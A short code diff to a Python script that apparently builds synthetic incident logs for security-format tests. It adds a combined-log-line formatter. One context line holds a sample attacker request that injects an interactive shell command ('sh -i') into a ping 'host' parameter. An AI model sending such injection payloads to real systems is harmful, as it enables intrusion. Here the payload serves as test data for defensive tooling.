@@ -53,6 +53,12 @@ requests.append((at(8, 12, 5), ATTACKER, 'GET', f'/ping?host=127.0.0.1;sh%20-i%2
 requests.sort()
 
 
+def combined(request):
+    """nginx/Apache combined log line for an entry of requests."""
+    t, ip, method, path, status, size, agent = request
+    return f'{ip} - - [{t.strftime("%d/%b/%Y:%H:%M:%S +0000")}] "{method} {path} HTTP/1.1" {status} {size} "-" "{agent}"'
+
+
 # Key events of the incident, the source for the formats that carry one record per security event (CEF, LEEF, ECS, OCSF, ...)
 SA_USER = 'system:serviceaccount:test-files:default'
 ADMIN_USER = 'admin@test-files.example'
